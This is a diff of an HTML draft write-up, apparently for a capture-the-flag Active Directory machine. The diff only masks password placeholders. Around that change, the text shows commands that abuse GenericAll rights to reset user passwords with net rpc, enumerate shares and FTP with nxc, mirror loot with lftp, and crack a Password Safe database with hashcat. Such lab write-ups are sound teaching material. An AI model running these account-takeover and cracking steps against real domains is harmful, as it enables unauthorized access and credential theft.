@@ -1333,12 +1333,12 @@ ethan holds DCSync privileges over the domain.</code></pre>
 <h3>Olivia &rarr; Michael (testing dead ends &amp; resetting the password)</h3>
 <p>Olivia has GenericAll over michael. Testing targeted Kerberoasting on michael produces a TGS ticket that does not crack cleanly. Attempting shadow credentials (bloodyAD add shadowCredentials followed by gettgtpkinit.py) fails with KDC_ERR_PADATA_TYPE_NOSUPP: the KDC does not accept the PKINIT pre-authentication that shadow-credential logins rely on. The error itself only shows that PKINIT is unsupported on this KDC, not why. The common cause is that no certificate services (ADCS) are deployed on the DC, but the evidence here does not by itself confirm that. Either way the shadow-credentials path is closed.</p>
 <p>Using GenericAll to reset michael's password directly succeeds:</p>
-<pre class="term"><code><span class="p">$</span> net rpc password "Michael" "&lt;NEW_PASSWORD&gt;" -U "administrator.htb/Olivia%################" -S "10.10.11.42"
-<span class="p">$</span> nxc smb 10.10.11.42 -u "Michael" -p "&lt;NEW_PASSWORD&gt;" --shares</code></pre>
+<pre class="term"><code><span class="p">$</span> net rpc password "Michael" "################" -U "administrator.htb/Olivia%################" -S "10.10.11.42"
+<span class="p">$</span> nxc smb 10.10.11.42 -u "Michael" -p "################" --shares</code></pre>
 <h3>Michael &rarr; Benjamin</h3>
 <p>Enumerating outbound control from michael shows michael can force a password change on benjamin:</p>
-<pre class="term"><code><span class="p">$</span> net rpc password "benjamin" "&lt;NEW_PASSWORD&gt;" -U "administrator.htb/Michael%&lt;NEW_PASSWORD&gt;" -S "10.10.11.42"
-<span class="p">$</span> nxc smb 10.10.11.42 -u "benjamin" -p "&lt;NEW_PASSWORD&gt;" --shares</code></pre>
+<pre class="term"><code><span class="p">$</span> net rpc password "benjamin" "################" -U "administrator.htb/Michael%################" -S "10.10.11.42"
+<span class="p">$</span> nxc smb 10.10.11.42 -u "benjamin" -p "################" --shares</code></pre>
 <pre class="term"><code>Olivia (GenericAll)
   |-- Targeted Kerberoast -----&gt; [Ticket obtained, no crack]
   |-- Shadow Credentials (PKINIT) -&gt; [KDC_ERR_PADATA_TYPE_NOSUPP / PKINIT unsupported]
@@ -1351,8 +1351,8 @@ ethan holds DCSync privileges over the domain.</code></pre>
       <h2>3. FTP loot, Backup.psafe3 cracking &amp; access as emily</h2>
       <div class="draft-content">
 <p>Listing FTP (21) as benjamin uncovers Backup.psafe3 (a Password Safe v3 database). We mirror it locally with lftp and crack the master password with hashcat (-m 5200):</p>
-<pre class="term"><code><span class="p">$</span> nxc ftp 10.10.11.42 -u "benjamin" -p "&lt;NEW_PASSWORD&gt;" --ls
-<span class="p">$</span> mkdir -p loot/ftp &amp;&amp; lftp 10.10.11.42 -u "benjamin,&lt;NEW_PASSWORD&gt;" -e 'set ftp:list-options -a; mirror . ./loot/ftp --parallel=40 --only-newer; bye'
+<pre class="term"><code><span class="p">$</span> nxc ftp 10.10.11.42 -u "benjamin" -p "################" --ls
+<span class="p">$</span> mkdir -p loot/ftp &amp;&amp; lftp 10.10.11.42 -u "benjamin,################" -e 'set ftp:list-options -a; mirror . ./loot/ftp --parallel=40 --only-newer; bye'
 <span class="p">$</span> file loot/ftp/Backup.psafe3
 <span class="p">$</span> hashcat loot/ftp/Backup.psafe3 /opt/wordlists/rockyou.txt -m 5200</code></pre>
 <p>Exporting the database entries and extracting username:password pairs yields credentials for multiple users (including alexander, emily, and emma):</p>
